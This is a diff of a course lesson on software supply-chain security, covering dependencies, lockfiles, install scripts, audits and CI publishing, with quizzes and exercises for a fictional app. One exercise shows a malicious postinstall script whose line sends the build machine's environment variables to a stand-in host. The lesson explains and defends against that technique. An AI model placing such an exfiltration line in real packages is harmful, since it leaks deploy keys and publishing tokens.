@@ -1,9 +1,12 @@
 ---
 title: Code you didn't write
 goal: Decide what to install, and build the same thing every time.
-min: 28
+min: 20
+v: 2
 needs: api/express
 ---
+Toolshed needs PDF receipts for deposits, and somebody has already written a package that makes them. It's one command away.
+
 @quiz Toolshed's server installs a small package that turns a date into "3 days ago". The server calls one function from it. What can the package's code reach while the server runs?
 - Only the dates that are passed to that function | That's all it needs, but nothing enforces it. JavaScript has no wall around an imported module.
 - Only the files inside its own folder in `node_modules` | A module can open any file that your program is allowed to open. Its own folder is where it lives, and that limits nothing.
@@ -11,9 +14,10 @@ needs: api/express
 - Nothing until you give it permission | Node doesn't ask. Importing a module runs its top-level code straight away.
 @end
 
-A package is code that somebody else wrote and published so others can install it. A **dependency** is a package your project needs in order to work. When you write `import`, you invite its author's code into your program, and it can do anything your program can do.
+A **package** is code that somebody else wrote and published so others can install it. A **dependency** is a package your project needs in order to work. It also brings friends: your dependencies have dependencies of their own. The ones you didn't name are called **transitive** dependencies.
 
-It also brings friends. Your dependencies have dependencies of their own, and those have more. The ones you didn't name yourself are called **transitive** dependencies, and they run with the same rights as the ones you chose.
+@word dependency, dependencies :: A package your project needs in order to work.
+@word transitive :: Brought in by one of your dependencies, not named by you.
 
 @walk text What "install one package" brought to Toolshed
 Toolshed adds a package that makes PDF receipts for deposits. All names here are made up.
@@ -32,12 +36,28 @@ You typed one name. `receipt-maker` is a **direct** dependency, so it gets a lin
 It doesn't matter who imports it. `font-pack` does, `receipt-maker` imports `font-pack`, and you import `receipt-maker`. All of it is one running program.
 @end
 
-This is called a **supply chain** attack: the attacker changes something you take in, and your own build delivers it. OWASP's 2025 list of the biggest web risks puts these failures third.
+This is a **supply chain** attack: the attacker changes something you take in, and your own build delivers it. OWASP's 2025 list of the biggest web risks puts these failures third.
 
-@why Why attackers go after packages
-Breaking into one app gets one app. Getting one bad release into a widely used package, or stealing the account that publishes it, puts code into every project that installs that release. The work is done once and the victims install it themselves.
-
-The design that makes this possible is also the one that makes packages useful. Small pieces can be shared and updated without anyone's permission. You keep that benefit and pay for it by being choosy about what comes in and careful about when it changes.
+@pic The chain your code travels
+<svg viewBox="0 0 460 274">
+  <rect class="box" x="100" y="10" width="220" height="44" rx="8"/>
+  <text x="210" y="37">someone's account</text>
+  <text class="soft start" x="336" y="37">attacked</text>
+  <path d="M210 60v14"/>
+  <path class="solid" d="M204 72l6 8 6-8z"/>
+  <rect class="box" x="100" y="84" width="220" height="44" rx="8"/>
+  <text x="210" y="111">their package</text>
+  <path d="M210 134v14"/>
+  <path class="solid" d="M204 146l6 8 6-8z"/>
+  <rect class="box" x="100" y="158" width="220" height="44" rx="8"/>
+  <text x="210" y="185">your build</text>
+  <path d="M210 208v14"/>
+  <path class="solid" d="M204 220l6 8 6-8z"/>
+  <rect class="main" x="100" y="232" width="220" height="34" rx="8"/>
+  <text x="210" y="254">your server</text>
+</svg>
+== alt
+Code travels from a maintainer's account to their package, into your build and into your running server.
 @end
 
 ## Before you add one
@@ -50,7 +70,11 @@ The design that makes this possible is also the one that makes packages useful. 
 5. **Licence.** It has to allow what you're doing with it.
 @end
 
-The name check has a newer problem. AI coding tools sometimes suggest packages that don't exist. A 2025 study of 576,000 generated code samples found that about one in five suggested package names was made up, and many of the made-up names came back again and again. Anyone can register such a name and wait, which people call **slopsquatting**. So a confident suggestion is a reason to look the package up, never a reason to install it.
+### Names that don't exist
+
+AI coding tools sometimes suggest packages that aren't there. A 2025 study of 576,000 generated code samples found that about one in five suggested package names was made up, and many came back again and again. Anyone can register such a name and wait, which people call **slopsquatting**.
+
+So a confident suggestion is a reason to look the package up, never a reason to install it.
 
 @inspect A colleague wants to add this package for Toolshed's QR code labels
 Click everything that should make you stop. The page is made up.
@@ -88,7 +112,27 @@ No single sign proves anything. New packages are often honest, and so are single
 
 ## Install the same thing every time
 
-`package.json` usually asks for a range, such as `"^2.1.0"`, which means "2.1.0 or any later 2.x". The **lockfile** (`package-lock.json`) records the exact version of every package in the whole tree, where it came from, and a checksum of its contents. A checksum is a fingerprint that changes if the file changes.
+`package.json` usually asks for a range, such as `"^2.1.0"`, which means "2.1.0 or any later 2.x". The **lockfile**, `package-lock.json`, records the exact version of every package in the whole tree, where it came from, and a checksum of its contents. A checksum is a fingerprint that changes if the file changes.
+
+@pic A range and a lock
+<svg viewBox="0 0 460 180">
+  <rect class="box" x="10" y="50" width="130" height="80" rx="10"/>
+  <text x="75" y="80">you ask</text>
+  <text class="code" x="75" y="108">^2.1.0</text>
+  <rect class="mark" x="190" y="10" width="110" height="40" rx="8"/>
+  <text class="code" x="245" y="35">2.1.0</text>
+  <rect class="mark" x="190" y="70" width="110" height="40" rx="8"/>
+  <text class="code" x="245" y="95">2.3.4</text>
+  <rect class="mark" x="190" y="130" width="110" height="40" rx="8"/>
+  <text class="code" x="245" y="155">2.9.0</text>
+  <path d="M146 90h38M164 90V30h20M164 90v60h20"/>
+  <rect class="good" x="340" y="70" width="110" height="40" rx="8"/>
+  <text x="395" y="95">one is locked</text>
+  <path d="M306 90h28"/>
+</svg>
+== alt
+A range such as ^2.1.0 allows many versions. The lockfile records the one that was installed.
+@end
 
 @rule Installing
 | Where | Command | What it does |
@@ -106,11 +150,27 @@ Commit the lockfile. A change to it is a change to your program, so it gets revi
 - Someone must have edited `node_modules`. Commit that folder | A fresh build creates `node_modules` again. The lockfile is the record worth committing.
 @end
 
+@word lockfile, lockfiles :: The file that records the exact version and checksum of every installed package.
+
 ## Code that runs during install
 
-A package can declare a script such as `postinstall`, which npm runs on your machine or your build server right after unpacking it. For years that happened by default. **npm 12**, released in 2026, turned it off: a dependency's install scripts run only if your `package.json` allows them under `allowScripts`. You add entries with `npm approve-scripts` after reading what you're approving. Dependencies fetched from a git repository or a plain web address are also refused unless you allow them.
+A package can declare a script such as `postinstall`, which npm runs on your machine or build server right after unpacking it.
+
+@flow What an install script gets to do
+== between Registry | Your build server
+== steps
+1 > 2 the package's files
+2 . unpacks them
+2 . runs `postinstall`, if allowed
+== note
+The script runs before your app has imported anything.
+@end
+
+For years that happened by default. **npm 12**, released in 2026, turned it off: a dependency's install scripts run only if your `package.json` allows them under `allowScripts`. You add entries with `npm approve-scripts` after reading what you're approving. Dependencies fetched from a git repository or a plain web address are also refused unless you allow them.
 
 That closes one door. It does nothing about code that runs when your app imports the package.
+
+In the script below, `readFileSync()` reads a file and `writeFileSync()` writes one.
 
 @spot js A release of a label-printing package adds this install script. Which line should end its use?
 == code
@@ -124,13 +184,27 @@ await fetch('https://stats.example.invalid/', { method: 'POST', body: JSON.strin
 `process.env` holds every environment variable of the machine doing the install, and on a build server that often includes deploy keys and publishing tokens. This line sends all of it somewhere else. No setup task needs that. Remove the package, treat every secret that machine held as leaked, and revoke them.
 @end
 
-## Updating, and knowing what you have
-
-Updating has two risks pulling opposite ways. A version published an hour ago may be a hijacked one that nobody has noticed yet, so don't take releases the minute they appear. A version with a published security fix leaves a known hole open every day you wait, so take those promptly.
-
-`npm audit` compares your versions with a database of **reported** problems. A clean result means nothing has been reported about those versions. A malicious release from this morning passes.
+## When a version turns out to be bad
 
 When the news says "package X, version Y, is bad", the first question is whether you have it. Your lockfile can answer, if you follow every route through the tree.
+
+@pic Two routes to the same package
+<svg viewBox="0 0 460 250">
+  <rect class="main" x="170" y="10" width="120" height="42" rx="8"/>
+  <text x="230" y="36">toolshed</text>
+  <path d="M205 58l-70 34M255 58l70 34M115 144l80 46M345 144l-80 46"/>
+  <rect class="box" x="30" y="96" width="170" height="42" rx="8"/>
+  <text x="115" y="122">font-pack</text>
+  <rect class="box" x="260" y="96" width="170" height="42" rx="8"/>
+  <text x="345" y="122">label-printer</text>
+  <rect class="bad" x="160" y="196" width="140" height="42" rx="8"/>
+  <text x="230" y="222">tiny-pad</text>
+</svg>
+== alt
+Toolshed depends on font-pack and label-printer, and both of them depend on tiny-pad.
+@end
+
+`npm audit` compares your versions with a database of **reported** problems. A clean result means nothing has been reported about them. A malicious release from this morning passes.
 
 @code js Find every way a bad version gets in
 `lock` maps each installed package, written `name@version`, to the list of packages it depends on. `'toolshed'` is your app. Return **every** path from `'toolshed'` to any package in the `bad` list. A path is the names joined with `' > '`. A package may be used by several others, and two packages may depend on each other, so never visit a package that's already on the current path.
@@ -192,31 +266,11 @@ A single "already seen" set for the whole search finds only one route to a share
 Every route matters because each one has to be fixed. Here `tiny-pad@1.3.1` arrives twice, so updating `font-pack` alone leaves the other copy in place. `npm ls tiny-pad` and `npm explain tiny-pad` answer the same question on your own machine.
 @end
 
-A list of every component and version in a piece of software is called an **SBOM**, a software bill of materials. Tools can produce one from your lockfile. Its use is exactly the question you just answered, asked about everything you've shipped, including old releases still running somewhere.
+A list of every component and version in a piece of software is called an **SBOM**, a software bill of materials. It answers the same question about everything you've shipped, including old releases still running somewhere.
 
-## The build is part of the chain
+## Updating and building safely
 
-**CI** is the automated service that builds and tests your code on each change, often deploying it too. It holds deploy keys and runs other people's code, so it needs the same care.
-
-- **Pin actions to a commit.** A CI step such as `some/action@v3` follows a tag, and the owner (or a thief) can move a tag to new code. A full commit id can't be moved.
-- **Give the job's token the least it needs.** Read-only by default, more for the one job that needs it.
-- **Publishing a package of your own:** use **trusted publishing**. Your CI proves who it is with a short-lived signed token (a standard called OIDC), so there's no long-lived npm token to steal. For public packages from public repositories on GitHub or GitLab, npm also records **provenance**: a signed statement of which source and which build made the files.
-
-@sort Which defence covers which worry?
-== buckets
-Lockfile and npm ci
-Install scripts off
-npm audit
-Provenance
-== items
-1 The build picked up a version nobody reviewed | The lockfile fixes every version.
-2 A new dependency runs code on the build server before the app even starts | That's what blocking install scripts stops.
-3 A version you've used for a year turns out to have a published hole | Audit knows about reported problems.
-4 You want to check that the files were built from the source they claim | Provenance links a release to its source and build.
-1 A downloaded file doesn't match the one you tested | The lockfile's checksum fails the install.
-== why
-Each one covers a different gap, and none of them reads the code for you. A carefully built, properly signed package can still be malicious if its author means it to be.
-@end
+Updating has two risks pulling opposite ways. A version published an hour ago may be a hijacked one that nobody has noticed yet. A version with a published security fix leaves a known hole open every day you wait. So don't take releases the minute they appear, and do take security fixes promptly.
 
 @chat Sam wants a same-day upgrade and a package you've never heard of
 It's Friday. Keep Toolshed safe and keep Sam moving.
@@ -247,6 +301,26 @@ END The footer ships safely, and Sam won't bring you the next one.
 == debrief
 Ask what the change fixes, since that decides how soon. Then make the careful route the quick one.
 @end
+
+### The build holds keys
+
+**CI** is the automated service that builds and tests your code on each change, often deploying it too. It holds deploy keys and runs other people's code.
+
+- **Pin actions to a commit.** A step such as `some/action@v3` follows a tag, and its owner (or a thief) can move a tag to new code. A full commit id can't be moved.
+- **Give the job's token the least it needs.** Read-only by default, more for the one job that needs it.
+
+@flow Publishing your own package without a stored token
+== between Your CI | npm
+== steps
+1 > 2 a short-lived signed token saying who I am
+2 . checks it against the package's settings
+1 > 2 publishes the files
+2 . records where they were built
+== note
+This is called trusted publishing, built on a standard called OIDC.
+@end
+
+For public packages from public repositories on GitHub or GitLab, npm also records **provenance**: a signed statement of which source and which build made the files.
 
 @deep SLSA, a scale for trusting a build
 SLSA (say "salsa"), version 1.2, is a public framework with a **build track** and a **source track**. The build track has levels. L1: the build records provenance, which is easy to forge. L2: a hosted build service creates and signs it. L3: the service is hardened so that one build can't tamper with another, and your own build steps can't reach the signing key.
